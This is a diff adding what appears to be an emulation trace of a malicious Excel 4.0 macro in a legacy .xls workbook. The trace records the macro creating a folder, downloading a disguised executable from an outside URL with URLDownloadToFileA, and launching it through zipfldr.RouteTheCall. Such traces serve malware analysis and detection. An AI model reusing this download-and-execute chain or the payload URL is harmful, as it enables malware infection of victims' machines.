@@ -1,0 +1,15 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: File2!A895
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: File2!A895
+XLM:A896                                         , HostAction        , REGISTER(AI894,AI895,AI896,AI897,,A906,9)
+XLM:A897                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Datop\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A898                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop\Nikdoama\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Datop\Nikdoama\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A899                                         , HostAction        , REGISTER(AI910&AI911&AI912&AI904,AI910&AI911&AI912&AI907&AI908&AI909,AI898,AI899,,A906,9)
+XLM:A900                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCJJ",0,"http://brandtodigital.com/pazpivrodq/7341010.png","C:\Datop\Nikdoama\Molst.exe",1,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://brandtodigital.com/pazpivrodq/7341010.png","C:\Datop\Nikdoama\Molst.exe",1,0) -> 0 [PartialEvaluation]
+XLM:A901                                         , HostAction        , REGISTER(AI903,AI913&AI914&AI915&AI916,AI905,AI906,,A906,9)
+XLM:A902                                         , HostAction        , CALL("zipfldr","RouteTheCall","JJCCCJ",0,"explorer","C:\Datop\Nikdoama\Molst.exe",0,0)
+WINRT                                            , CallDLL           , zipfldr.RouteTheCall(0,"explorer","C:\Datop\Nikdoama\Molst.exe",0,0) -> 0 [PartialEvaluation]
+XLM:A908                                         , End               , HALT()
